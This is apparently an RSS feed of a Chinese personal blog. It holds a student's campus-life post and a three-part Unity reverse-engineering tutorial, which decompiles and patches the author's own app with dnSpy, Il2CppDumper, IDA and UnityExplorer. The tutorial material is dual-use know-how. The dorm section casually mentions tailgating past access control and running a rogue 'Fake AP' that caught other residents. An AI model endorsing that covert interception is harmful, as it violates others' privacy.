+&lt;p&gt;震驚南部人三百年系列，有菜有海鮮居然兩百有找&lt;br /&gt;
+來台北之前都沒吃過這種食物，公館附近很多間就不瞎推薦了&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;稻咖哩&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：B&lt;/li&gt;
+&lt;li&gt;地點：溫州街&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;聽說起司豬肉咖哩很好吃，但我每次（兩次）去都賣完了&lt;br /&gt;
+墨魚咖哩的趣味性十足，衝著能看到未來的大老闆們滿嘴黑這點就值得一去&lt;br /&gt;
+&lt;img src=&quot;image-4.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;義樂麵屋&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：B&lt;/li&gt;
+&lt;li&gt;地點：羅斯福路&lt;/li&gt;
+&lt;li&gt;推薦餐點：青醬義大利麵&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;用優惠券之後挺划算，沒有優惠券的話找你住水源的同學拿&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-8.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;200 元以上&lt;/h3&gt;
+&lt;h4&gt;小灶咖咖哩&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：A&lt;/li&gt;
+&lt;li&gt;地點：汀州路&lt;/li&gt;
+&lt;li&gt;推薦餐點：紅酒牛肉咖哩&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;乞丐如我，200 元以上的餐廳我通常是不吃的，除非忍不住。&lt;br /&gt;
+清爽的咖哩，必吃系列。不過他們搬家之後我還沒吃過&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-9.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;水源夜市&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：A&lt;/li&gt;
+&lt;li&gt;地點：水源市場&lt;/li&gt;
+&lt;li&gt;推薦餐點：燒肉冠軍侯、放羊吃草、素食地瓜球、吉拿棒、煎鳥蛋&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;財富自由大概就是去夜市不用看價格吧&lt;br /&gt;
+除了煎餅果子跟煎蔥餅還沒吃過，個人覺得這五家是最優的&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-10.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;榮譽榜&lt;/h3&gt;
+&lt;h4&gt;鳳城&lt;/h4&gt;
+&lt;p&gt;上完體育課配上鳳城三件套，夫復何求。&lt;/p&gt;
+&lt;h4&gt;麗宴精緻快餐&lt;/h4&gt;
+&lt;p&gt;有湯可以喝的學餐。&lt;/p&gt;
+&lt;h4&gt;各種附餐點的活動&lt;/h4&gt;
+&lt;p&gt;跟剩食社團一樣是 CP 值帝王&lt;br /&gt;
+蹭飯吃得好，月底沒煩惱。&lt;/p&gt;
+&lt;h2&gt;大一上的幾個抉擇&lt;/h2&gt;
+&lt;p&gt;大一上有些選擇讓我猶豫很久，分享一些我的看法。&lt;/p&gt;
+&lt;h3&gt;宿舍&lt;/h3&gt;
+&lt;p&gt;懶人包：BOT&lt;/p&gt;
+&lt;h4&gt;男一/BOT 都幾&lt;/h4&gt;
+&lt;p&gt;當初在男一跟 BOT 之間掙扎很久，聽說 BOT 有幾個缺點，但住進來發現都問題不大。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;很貴
+&lt;ul&gt;
+&lt;li&gt;租屋補助過後 BOT 還是比男一舍貴不少，但光是獨立衛浴就絕對值得花這個錢。&lt;/li&gt;
+&lt;li&gt;其實只有單人房特別貴，雙人房或三人房的價格都蠻有競爭力的。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;離系館很遠
+&lt;ul&gt;
+&lt;li&gt;水源距離騎腳踏車十幾分鐘的路程，很近啦&lt;/li&gt;
+&lt;li&gt;長興離系館很近；水源離捷運站比較近&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;很難抽
+&lt;ul&gt;
+&lt;li&gt;我是第一輪就抽到第一志願&lt;/li&gt;
+&lt;li&gt;聽說今年新生是備取都有上，應該有心等都能住&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;管很嚴
+&lt;ul&gt;
+&lt;li&gt;要刷兩次門禁，但我都跟在別人後面進&lt;/li&gt;
+&lt;li&gt;D卡都說不能帶異性，但我的 Fake AP 有抓到人偷帶&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;交不到朋友
+&lt;ul&gt;
+&lt;li&gt;BOT 也有多人房，不過是外生比較多&lt;/li&gt;
+&lt;li&gt;確實住男一認識同系的機會比較大（畢竟是四人房）&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;當然有條件的話在外租房最舒適。&lt;/p&gt;
+&lt;h4&gt;BOT 奇聞軼事&lt;/h4&gt;
+&lt;p&gt;開學三個月，住雙人房的我遇過三個室友，前兩個太酷了實在是必須記錄下來
+第一個室友很晚入住，哲學系研究所的學長，他的 blog 寫很多有趣的辯題也得很多校內的獎項，重點是他還幫付電費跟買浴室小物，優質室友。不過他一入住就說會搬去單人房，排到之後就馬上搬走了。&lt;/p&gt;
+&lt;p&gt;第二個室友實在骨骼清奇，會在我用電腦的時候站在我後面不發一語，問他只會說「我控制不了自己」，後來他休學回國治病了，留了兩雙我們兩個都穿不下的名牌球鞋跟一串衛生紙給我，人其實挺好的。&lt;/p&gt;
+&lt;p&gt;第三個室友是整棟宿舍最頂的室友沒有之一，付了錢辦了入住就沒出現過。&lt;/p&gt;
+&lt;h3&gt;宿營&amp;amp;系烤&amp;amp;舞會&lt;/h3&gt;
+&lt;p&gt;懶人包：E 人參加，I 人不用參加。&lt;/p&gt;
+&lt;h4&gt;宿營&lt;/h4&gt;
+&lt;p&gt;喜歡跟人互動的話就會玩得很開心，不喜歡的話就會很坐牢。&lt;br /&gt;
+如果你跟我一樣不敢跟女生交流的話也不用擔心，因為基本上全都是資工系的&lt;br /&gt;
+現在比較熟的同學有一半都是宿營講過話的，有參加有差
+再講更多就會暴雷了，總之就是活動都很用心舉辦。&lt;/p&gt;
+&lt;h4&gt;系烤&lt;/h4&gt;
+&lt;p&gt;通常會跟認識的人團報，而且是開學後的活動，所以不像宿營那樣可以認識很多系上的同學&lt;br /&gt;
+不參加也沒關係的活動，但我有交到新朋友所以還不錯ㄏ&lt;/p&gt;
+&lt;h4&gt;舞會&lt;/h4&gt;
+&lt;p&gt;以為是很認真的跳舞活動所以沒報名，後來才知道好像跟南部的耶誕晚會差不多概念&lt;br /&gt;
+看同學限動感覺就是去夜店玩，有符合 dress code 的衣服可以去看看&lt;/p&gt;
+&lt;h3&gt;系學會費&lt;/h3&gt;
+&lt;p&gt;懶人包：系核可繳，系邊可不繳。&lt;/p&gt;
+&lt;p&gt;繳系學會費最大的好處就是有衣服、系櫃、工作坊，如果其中兩樣你有需求的話蠻值得繳的，很划算。&lt;br /&gt;
+但我沒加系隊不太需要櫃子，工作坊教的也是蠻簡單的東西（Markdown、LaTeX、Linux 基本操作等）&lt;br /&gt;
+擔心不能打桌遊或麻將的話就想多了，我都蹭有繳錢的人。&lt;/p&gt;
+&lt;h3&gt;社團&lt;/h3&gt;
+&lt;p&gt;懶人包：不加社團也可以。&lt;/p&gt;
+&lt;p&gt;學校很多各式各樣的社團，進來才知道沒有資安社，&lt;br /&gt;
+後來想加蛋糕社，結果收滿了不給加，下學期的招生表單也是五天就閃電關閉，都把他們粉專設搶先看了還是沒看到貼文，被臉書搞超級難過的，希望畢業之前有機會去做蛋糕。&lt;br /&gt;
+雖然沒加社團也不會有什麼影響，但少了認識外系同學的機會非常可惜。&lt;/p&gt;
+&lt;h3&gt;實習&lt;/h3&gt;
+&lt;p&gt;懶人包：經驗/GPA 二選一&lt;/p&gt;
+&lt;p&gt;前面幾樣我都掙扎蠻久的，實習倒是沒怎麼考慮就衝了&lt;br /&gt;
+之前就挺嚮往在業界實習，目前為止是沒後悔，分享一些從我的個人經驗整理的優缺點&lt;/p&gt;
+&lt;p&gt;優點：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;可以跟偶像共處一室 &amp;gt;///&amp;lt;
+&lt;ul&gt;
+&lt;li&gt;以前只能遠觀的大神級人物現在就是老闆/同事&lt;/li&gt;
+&lt;li&gt;現在知道君王論就是 bullshit，優秀的領導者能讓底下的人不自覺地拿出好表現。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;累積工作經驗
+&lt;ul&gt;
+&lt;li&gt;實習之後才知道大人都在騙人，工作比讀書開心很多（希望三十年內我都這麼想）&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;li&gt;白嫖公司資源
+&lt;ul&gt;
+&lt;li&gt;各種層面上的資源，總之會比想像中的多很多&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;缺點：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;比較忙一點&lt;/li&gt;
+&lt;li&gt;錢比家教少
+&lt;ul&gt;
+&lt;li&gt;除非你天賦異稟，不然實習薪水會比拿著台大身分接家教低&lt;/li&gt;
+&lt;li&gt;老實說前面那些優點不用付錢就賺爛了，有錢拿根本是 Stealing deal&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;個人是 GPA 放推也可以接受大岩壁，自然是不會放過實習這種大好機會&lt;br /&gt;
+如果你想發家致富或是要追求書卷獎的話就不太適合了&lt;/p&gt;
+&lt;h3&gt;Ubike 還是買腳踏車&lt;/h3&gt;
+&lt;p&gt;騎了一整學期的 Ubike，確實可行但建議買一台腳踏車&lt;br /&gt;
+只要因為全有全無律遲到一次就會後悔不買車了&lt;/p&gt;
+&lt;h3&gt;待在系館&lt;/h3&gt;
+&lt;p&gt;強者學姐寫的文章提到要常去系館才不會被強者們拋下&lt;br /&gt;
+目前沒啥感覺，可能我太笨沒發現已經被拋下了🥲，不過系核們確實常待在系館。&lt;/p&gt;
+</content:encoded></item><item><title>Unity 逆向入門第三篇：UnityExplorer</title><link>https://flydragonw.github.io/posts/unity_reverse_3/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/unity_reverse_3/</guid><description>Unity 遊戲逆向的一些小技巧</description><pubDate>Mon, 12 Aug 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.unity_reverse_3&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;AIS3 結束了，繼續寫這個系列&lt;br /&gt;
+這篇會介紹一些酷酷的工具像是 &lt;a href=&quot;https://github.com/sinai-dev/UnityExplorer&quot;&gt;UnityExplorer&lt;/a&gt;、&lt;a href=&quot;https://github.com/Perfare/AssetStudio&quot;&gt;AssetStudio&lt;/a&gt;&lt;/p&gt;
+&lt;h2&gt;MelonLoader + UnityExplorer&lt;/h2&gt;
+&lt;p&gt;除了乖乖用 IL2CPPDumper 反編譯以外，還有更粗暴的選擇：MOD&lt;br /&gt;
+甭管他是 IL2CPP 還是 Mono，UnityExplorer 直接一刀殺進去。&lt;/p&gt;
+&lt;p&gt;&lt;a href=&quot;https://github.com/LavaGang/MelonLoader&quot;&gt;MelonLoader&lt;/a&gt; 搭配上 &lt;a href=&quot;https://github.com/sinai-dev/UnityExplorer&quot;&gt;UnityExplorer&lt;/a&gt; 實在是非常強大，建議看完這篇直接上手體驗，用過都說讚。&lt;/p&gt;
+&lt;h3&gt;安裝方法&lt;/h3&gt;
+&lt;p&gt;先安裝 &lt;a href=&quot;https://github.com/LavaGang/MelonLoader&quot;&gt;MelonLoader&lt;/a&gt;，選擇遊戲執行檔後按 install 就好，非常銀杏（建議都用v0.5.X）&lt;br /&gt;
+失敗的話也可以換成其他的 MOD Loader 試試看&lt;br /&gt;
+&lt;img src=&quot;image-4.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;安裝完成後執行遊戲，除了遊戲畫面還會多出現一個視窗&lt;/p&gt;
+&lt;p&gt;接下來再安裝 &lt;a href=&quot;https://github.com/sinai-dev/UnityExplorer&quot;&gt;UnityExplorer&lt;/a&gt;，Release 找到對應檔案之後解壓會是這兩個資料夾&lt;br /&gt;
+&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;直接複製到遊戲資料夾就好了&lt;br /&gt;
+&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;接下來再執行遊戲就會看到酷酷的視窗
+&lt;img src=&quot;image-5.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;如何使用&lt;/h3&gt;
+&lt;p&gt;最主要就是兩個功能&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;Explore Scene&lt;/li&gt;
+&lt;li&gt;Hook&lt;/li&gt;
+&lt;/ol&gt;
+&lt;h4&gt;Explore Scene&lt;/h4&gt;
+&lt;p&gt;既然叫做 Unity Explorer，具體是怎麼個 Explore 法呢？&lt;/p&gt;
+&lt;p&gt;可以看到當前這個 Scene 有哪些 GameObject&lt;br /&gt;
+當然也可以透過 Load Scene 直接到其他的場景&lt;br /&gt;
+&lt;img src=&quot;image-6.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;對著好奇的 Object 點一下，就可以查看它的詳細資料&lt;/p&gt;
+&lt;p&gt;針對這個 Object 就有這些事情可以做&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;複製/破壞&lt;/li&gt;
+&lt;li&gt;改變 Active State&lt;/li&gt;
+&lt;li&gt;改變 Transform&lt;/li&gt;
+&lt;li&gt;改變 Tag/Layer/Flag&lt;/li&gt;
+&lt;li&gt;新增子物件/Component&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;&lt;img src=&quot;image-7.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;對著 Component 點一下，也可以進一步查看或是修改&lt;br /&gt;
+像這邊 Grounded、timer、self 三個變數都可以去做修改&lt;br /&gt;
+也可以直接呼叫裡面的 Function&lt;br /&gt;
+&lt;img src=&quot;image-8.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;例如這邊我把紅球的 self 替換成黃球的 prefab&lt;br /&gt;
+就可以有這種效果&lt;br /&gt;
+&lt;img src=&quot;image-9.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;看到這裡，你可能會覺得這是標題詐騙，怎麼都在玩甚麼 Object 說好的 Explore 呢&lt;br /&gt;
+其實用 Freecam 功能就可以&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-10.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;網路上有些&quot;拆包&quot;或是&quot;開發者視角&quot;相關的影片應該有很大一部分就是用這個 Freecam 功能&lt;/p&gt;
+&lt;h4&gt;C# Console &amp;amp; Hook&lt;/h4&gt;
+&lt;p&gt;UnityExplorer 真正的強大之處是可以執行自己寫的 C# Code 跟輕鬆做到 Hook&lt;/p&gt;
+&lt;p&gt;這是用 C# Console 執行以下程式碼的結果，可以得到福壽螺卵&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;GameObject hori = GameObject.Find(&quot;Horizontal&quot;);
+hori.GetComponent&amp;lt;Rigidbody&amp;gt;().useGravity = false;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;image-11.png&quot; alt=&quot;alt text&quot; /&gt;
+當然這只是個演示，拿來做 Inspector 就能做到的事還是大材小用了&lt;/p&gt;
+&lt;p&gt;Hook 功能也是特別好用，這邊 Hook 掉 OncollisionEnter&lt;br /&gt;
+只要發生碰撞就把對方 GameObject Destroy 掉&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;UnityEngine.Object.Destroy(__0.gameObject);
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;image-12.png&quot; alt=&quot;alt text&quot; /&gt;
+&lt;img src=&quot;image-13.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;之後應該會繼續寫靶機 Writeup（Hopefully），Unity 第四篇我想找實際的案例所以之後再說 差低&lt;/p&gt;
+</content:encoded></item><item><title>Unity 逆向入門第二篇：反編譯</title><link>https://flydragonw.github.io/posts/unity_reverse_2/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/unity_reverse_2/</guid><description>Unity 遊戲逆向的一些小技巧</description><pubDate>Wed, 24 Jul 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.unity_reverse_2&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這篇是用 &lt;a href=&quot;https://github.com/dnSpy/dnSpy&quot;&gt;DnSpy&lt;/a&gt; 反編譯 Mono Build 的 Unity App&lt;br /&gt;
+還有用 &lt;a href=&quot;https://github.com/Perfare/Il2CppDumper&quot;&gt;Il2CppDumper&lt;/a&gt; 反編譯 IL2CPP Build&lt;/p&gt;
+&lt;h2&gt;DnSpy 反編譯 Mono Build&lt;/h2&gt;
+&lt;p&gt;一樣用&lt;a href=&quot;https://github.com/FlyDragonW/Projectile-Motion-Simulator&quot;&gt;我高一的物理作業&lt;/a&gt;當例子&lt;/p&gt;
+&lt;p&gt;用 DnSpy 打開 &lt;code&gt;Assembly-CSharp.dll&lt;/code&gt; (File &amp;gt; Open)&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;&amp;lt;app目錄&amp;gt;\&amp;lt;app名稱&amp;gt;_Data\Managed\Assembly-CSharp.dll
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;image.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;打開後可以在 Assembly Explorer 看到 ball 這個 Script&lt;br /&gt;
+&lt;img src=&quot;image-1.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;反編譯的結果是這樣的：&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;using System;
+using UnityEngine;
+
+// Token: 0x02000002 RID: 2
+public class ball : MonoBehaviour
+{
+	// Token: 0x06000001 RID: 1 RVA: 0x00002050 File Offset: 0x00000250
+	private void Start()
+	{
+		Object.Instantiate&amp;lt;GameObject&amp;gt;(this.self);
+	}
+
+	// Token: 0x06000002 RID: 2 RVA: 0x00002060 File Offset: 0x00000260
+	private void FixedUpdate()
+	{
+		this.timer += Time.deltaTime;
+		if (this.timer &amp;gt;= 0.4f &amp;amp;&amp;amp; !this.Grounded)
+		{
+			this.timer = 0f;
+			Object.Instantiate&amp;lt;GameObject&amp;gt;(this.self, base.transform.position, base.transform.rotation);
+		}
+	}
+
+	// Token: 0x06000003 RID: 3 RVA: 0x000020C1 File Offset: 0x000002C1
+	private void OnCollisionEnter(Collision collision)
+	{
+		this.Grounded = true;
+	}
+
+	// Token: 0x04000001 RID: 1
+	public GameObject self;
+
+	// Token: 0x04000002 RID: 2
+	private float timer;
+
+	// Token: 0x04000003 RID: 3
+	private bool Grounded;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;不能說很像，只能說一模一樣&lt;/p&gt;
+&lt;p&gt;試玩一下這個 App，按下 Drop 後會放掉球&lt;br /&gt;
+&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;假設我覺得這個軌跡不夠密集，該怎麼 Patch 呢？&lt;/p&gt;
+&lt;p&gt;很簡單，對著你想修改的部分按右鍵就好了&lt;br /&gt;
+&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;原本是每 0.4 秒產生一次，現在我改成每 0.1 秒產生一次&lt;br /&gt;
+&lt;img src=&quot;image-4.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;Compile 可能會報錯，照著錯誤訊息修改一下就可以了
+&lt;img src=&quot;image-5.png&quot; alt=&quot;alt text&quot; /&gt;
+&lt;img src=&quot;image-6.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;成功 Compile 之後可以看到我們做的修改
+&lt;img src=&quot;image-7.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;修改完成後記得要存檔&lt;/strong&gt;（ctrl + shift + s）&lt;/p&gt;
+&lt;p&gt;存檔完就可以去看看效果&lt;br /&gt;
+&lt;img src=&quot;image-8.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;接下來就可以發揮你的想像力了，例如我想修改球的大小&lt;br /&gt;
+&lt;img src=&quot;image-9.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;那結果就會是這樣的&lt;br /&gt;
+&lt;img src=&quot;image-10.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;IL2CPP&lt;/h2&gt;
+&lt;p&gt;前面說到如果是 Mono Build 可以直接用 DnSpy，但遊戲廠商也不傻，基本上都會用上 IL2CPP&lt;br /&gt;
+有的還會加殼，不過那應該可以再寫一篇了&lt;/p&gt;
+&lt;p&gt;總之想要逆向 IL2CPP 可以用 &lt;a href=&quot;https://github.com/Perfare/Il2CppDumper&quot;&gt;Il2CppDumper&lt;/a&gt; + IDA&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;Il2CppDumper&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;執行 &lt;code&gt;Il2CppDumper.exe&lt;/code&gt; 依序選擇 &lt;code&gt;GameAssembly.dll&lt;/code&gt; 和 &lt;code&gt;global-metadata.dat&lt;/code&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;&amp;lt;app目錄&amp;gt;\GameAssembly.dll
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;&amp;lt;app目錄&amp;gt;\&amp;lt;app名稱&amp;gt;_Data\il2cpp_data\Metadata\global-metadata.dat
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;image-13.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-14.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;DnSpy &lt;code&gt;Assembly-CSharp.dll&lt;/code&gt;&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;Il2CppDumper\DummyDll\
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;可以看到函數名稱和變數等，接下來還需要反編譯出內部邏輯
+&lt;img src=&quot;image-15.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;IDA &lt;code&gt;GameAssembly.dll&lt;/code&gt;&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;&amp;lt;app目錄&amp;gt;\GameAssembly.dll
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;接下來要用到 &lt;code&gt;ida_with_struct_py3.py&lt;/code&gt; 這個腳本&lt;/p&gt;
+&lt;p&gt;在 IDA 裡按 Alt + F7 或是 File &amp;gt; Script File 選擇腳本&lt;br /&gt;
+&lt;img src=&quot;image-16.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;再來是 &lt;code&gt;script.json&lt;/code&gt;&lt;br /&gt;
+&lt;img src=&quot;image-17.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;最後是 &lt;code&gt;il2cpp.h&lt;/code&gt;&lt;br /&gt;
+&lt;img src=&quot;image-18.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;成功ㄌ&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;&lt;img src=&quot;image-19.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;沒想到 Il2CppDumper 跟 AssetStudio 的作者是同個人&lt;/p&gt;
+</content:encoded></item><item><title>Unity 逆向入門第一篇：開發一個 Unity App</title><link>https://flydragonw.github.io/posts/unity_reverse_1/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/unity_reverse_1/</guid><description>Unity 遊戲逆向的一些小技巧</description><pubDate>Tue, 23 Jul 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.unity_reverse_1&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;&lt;s&gt;HTB 訂閱到期ㄌ，窮困潦倒所以暫時停更&lt;/s&gt;&lt;/p&gt;
+&lt;p&gt;先打預防針：這系列只會講很簡單的東西，內容也可能會有錯誤&lt;br /&gt;
+希望可以拋磚引玉看到更多人分享自己學的東東，不要再內捲偷藏招了XD&lt;br /&gt;
+如果你對 Unity 逆向有興趣的話就看下去吧 &amp;gt;.0&lt;/p&gt;
+&lt;h2&gt;一個 Unity App 裡面都有些啥&lt;/h2&gt;
+&lt;p&gt;條件允許的話建議還是動手做做看，印象會比較深&lt;/p&gt;
+&lt;p&gt;這邊就拿&lt;a href=&quot;https://github.com/FlyDragonW/Projectile-Motion-Simulator&quot;&gt;我高一的物理作業&lt;/a&gt; 當例子，來看看一個 Unity App 裡面有哪些東西&lt;/p&gt;
+&lt;p&gt;總之大概有這些東西：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;Scenes（場景）&lt;/li&gt;
+&lt;li&gt;GameObjects：Scene 裡的物體，Player、Camera 等&lt;/li&gt;
+&lt;li&gt;Assets：C# script、圖片、模型、材質、Prefab 等&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;&lt;img src=&quot;image.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;Scene&lt;/h3&gt;
+&lt;p&gt;一個 Unity App 可能會有很多個場景，這個專案只有一個 Sample Scene&lt;br /&gt;
+&lt;img src=&quot;image-1.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;Scene 底下會有 GameObject，也就是使用者透過 Camera 可以看到的東西&lt;br /&gt;
+Canvas 存放的是跟 UI 有關的 GameObject
+&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;GameObject&lt;/h3&gt;
+&lt;p&gt;GameObject 底下則是可以有各種 Component&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Transform：位置/旋轉/大小&lt;/li&gt;
+&lt;li&gt;Collider：碰撞體，會和其他 Collider 發生碰撞&lt;/li&gt;
+&lt;li&gt;Rigidbody：鋼體，代表這個 GameObject 可以受到力量作用&lt;/li&gt;
+&lt;li&gt;Script
+&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3&gt;Assets&lt;/h3&gt;
+&lt;p&gt;各種東西都在這&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-4.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;Script&lt;/h3&gt;
+&lt;p&gt;這邊來看 Ball 這個 Script&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;public class ball : MonoBehaviour
+{
+    public GameObject self;
+    float timer;
+    bool Grounded;
+    void Start()
+    {
+        Instantiate(self);
+    }
+    void FixedUpdate()
+    {
+        
+        timer += Time.deltaTime;
+        if(timer &amp;gt;= 0.4f &amp;amp;&amp;amp; !Grounded)
+        {
+            timer = 0;
+            Instantiate(self,transform.position,transform.rotation);
+        }
+    }
+
+    private void OnCollisionEnter(Collision collision)
+    {
+        Grounded = true;    
+    }
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;ol&gt;
+&lt;li&gt;
+&lt;p&gt;Start()：Scene 的第一幀會執行 Start()&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;Update() / FixedUpdate()：開始後每一幀都會執行 Update()，FixedUpdate 解釋起來會比較複雜，可以簡單理解成每秒會執行很多次就好&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;Instantiate()：生成 GameObject&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
